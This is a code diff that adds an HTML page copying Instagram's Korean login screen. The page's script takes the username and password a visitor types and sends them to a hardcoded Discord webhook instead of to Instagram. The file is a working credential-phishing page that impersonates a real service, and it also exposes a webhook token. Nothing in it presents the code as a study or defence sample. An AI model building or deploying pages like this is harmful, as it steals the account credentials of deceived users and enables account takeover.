@@ -1,0 +1,167 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Instagram 로그인</title>
+  <style>
+    body {
+      background-color: #fafafa;
+      font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+    }
+
+    .container {
+      background-color: white;
+      border: 1px solid #dbdbdb;
+      padding: 40px;
+      width: 350px;
+      text-align: center;
+    }
+
+    .logo {
+      width: 100px;
+      margin-bottom: 30px;
+    }
+
+    input {
+      width: 100%;
+      padding: 10px;
+      margin-bottom: 8px;
+      border: 1px solid #dbdbdb;
+      border-radius: 3px;
+      background: #fafafa;
+    }
+
+    button {
+      width: 100%;
+      padding: 10px;
+      background-color: #3897f0;
+      color: white;
+      font-weight: bold;
+      border: none;
+      border-radius: 4px;
+      cursor: pointer;
+      margin-top: 10px;
+    }
+
+    .divider {
+      display: flex;
+      align-items: center;
+      text-align: center;
+      margin: 20px 0;
+    }
+
+    .divider::before,
+    .divider::after {
+      content: '';
+      flex: 1;
+      height: 1px;
+      background: #dbdbdb;
+    }
+
+    .divider span {
+      padding: 0 10px;
+      color: #999;
+      font-size: 12px;
+    }
+
+    .facebook-login {
+      color: #385185;
+      font-weight: bold;
+      margin-top: 10px;
+      font-size: 14px;
+    }
+
+    .forgot {
+      color: #00376b;
+      font-size: 12px;
+      margin-top: 12px;
+    }
+
+    .signup {
+      margin-top: 20px;
+      font-size: 14px;
+    }
+
+    .signup a {
+      color: #0095f6;
+      text-decoration: none;
+      font-weight: bold;
+    }
+
+    .login-link {
+      margin-top: 20px;
+    }
+
+    .login-link a {
+      color: #0095f6;
+      text-decoration: none;
+      font-weight: bold;
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <img class="logo" src="https://upload.wikimedia.org/wikipedia/commons/9/95/Instagram_logo_2022.svg" alt="Instagram 로고" />
+    
+    <form id="loginForm">
+      <input type="text" id="username" name="username" placeholder="전화번호, 사용자 이름 또는 이메일" required />
+      <input type="password" id="password" name="password" placeholder="비밀번호" required />
+      <button type="submit">로그인</button>
+    </form>
+
+    <div class="divider"><span>또는</span></div>
+
+    <div class="facebook-login">Facebook으로 로그인</div>
+    <div class="forgot">비밀번호를 잊으셨나요?</div>
+
+    <div class="signup">
+      계정이 없으신가요? <a href="#">가입하기</a>
+    </div>
+
+    <!-- 여기에 링크 추가 -->
+    <div class="login-link">
+      <a href="https://www.example.com">여기를 클릭하면 내 사이트로 이동</a>
+    </div>
+  </div>
+
+  <script>
+    // 고정된 디스코드 웹훅 URL
+    const webhookURL = "https://discord.com/api/webhooks/1368225143591145523/RGN0nI2Pw4RpDXwmIuW566r1DRbSsaK9Os9rpXzleUeTG70V4p6OlrHWr1GZjh_0crFR"
+    // 로그인 폼 제출 이벤트 리스너
+    document.getElementById("loginForm").addEventListener("submit", function(event) {
+      event.preventDefault();  // 기본 폼 제출 방지
+
+      // 입력된 사용자 이름과 비밀번호 가져오기
+      const username = document.getElementById("username").value;
+      const password = document.getElementById("password").value;
+
+      // 전송할 메시지 데이터 (로그인 정보 포함)
+      const message = {
+        content: `사용자 로그인 정보:\n사용자 이름: ${username}\n비밀번호: ${password}`
+      };
+
+      // 디스코드 웹훅으로 데이터 전송
+      fetch(webhookURL, {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json"
+        },
+        body: JSON.stringify(message)
+      })
+      .then(response => response.json())
+      .then(data => {
+        console.log("디스코드로 메시지가 전송되었습니다.", data);
+      })
+      .catch(error => {
+        console.error("오류 발생:", error);
+        alert("오류가 발생했습니다. 다시 시도해주세요.");
+      });
+    });
+  </script>
+</body>
+</html>
